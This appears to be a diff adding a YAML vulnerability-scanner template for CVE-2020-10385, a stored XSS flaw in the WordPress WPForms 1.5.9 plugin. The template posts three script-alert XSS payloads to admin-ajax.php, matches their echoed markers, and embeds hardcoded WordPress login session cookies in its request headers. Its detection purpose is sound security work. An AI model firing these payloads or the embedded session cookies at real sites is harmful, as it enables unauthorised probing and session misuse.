@@ -1,0 +1,75 @@
+Id:
+VulnIde: 'vuln-Tss-20952'
+Name: '(CVE-2020-10385) WordPress Plugin - WPForms 1.5.9 储存型xss（同结构参数变体合并 x3）'
+CVEId: 'CVE-2020-10385'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/wp-admin/admin-ajax.php?q=$payload'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Cookie: wp-saving-post=15-saved; wordpress_db156a460ca831632324809820a538ce=jinson%7C1582145873%7CBKGMGaw77TcSEz7kE0ijBd8VfAq7KwALhBVfKNRbKst%7Cf826697f923b7f17c30049eea275c6523b7e2418ab354e106c50f0314b9bdae9; comment_author_email_db156a460ca831632324809820a538ce=dev-email@flywheel.local; comment_author_db156a460ca831632324809820a538ce=jinson; wp-settings-time-1=1581973079; wordpress_test_cookie=WP+Cookie+check; wordpress_logged_in_db156a460ca831632324809820a538ce=jinson%7C1582145873%7CBKGMGaw77TcSEz7kE0ijBd8VfAq7KwALhBVfKNRbKst%7Cbaecd49d797bff21499da712891744737c67fd481d59e04a952554579f26c637
+    Payloads:
+      - '"><script>alert(tss103852)</script>'
+      - '"><script>alert(tss103853)</script>'
+      - '"><script>alert(tss010385)</script>'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（3 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      tss103852
+      tss103853
+      tss010385
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.1'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /wp-admin/admin-ajax.php，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-cve-2020-10385-2.yaml | (CVE-2020-10385) WordPress Plugin - WPForms 1.5.9 
+  - vuln-cve-2020-10385-3.yaml | (CVE-2020-10385) WordPress Plugin - WPForms 1.5.9 
+  - vuln-cve-2020-10385.yaml | (CVE-2020-10385) WordPress Plugin - WPForms 1.5.9 
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  https://nvd.nist.gov/vuln/detail/CVE-2020-10385 http://www.0-sec.org
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: (CVE-2020-10385) WordPress Plugin - WPForms 1.5.9 储存型xss（同结构参数变体合并 x3）
+    Description: |
+      【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /wp-admin/admin-ajax.php，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-cve-2020-10385-2.yaml | (CVE-2020-10385) WordPress Plugin - WPForms 1.5.9 
+      - vuln-cve-2020-10385-3.yaml | (CVE-2020-10385) WordPress Plugin - WPForms 1.5.9 
+      - vuln-cve-2020-10385.yaml | (CVE-2020-10385) WordPress Plugin - WPForms 1.5.9 
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x3)
+    Description: |
+      Merged from 3 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
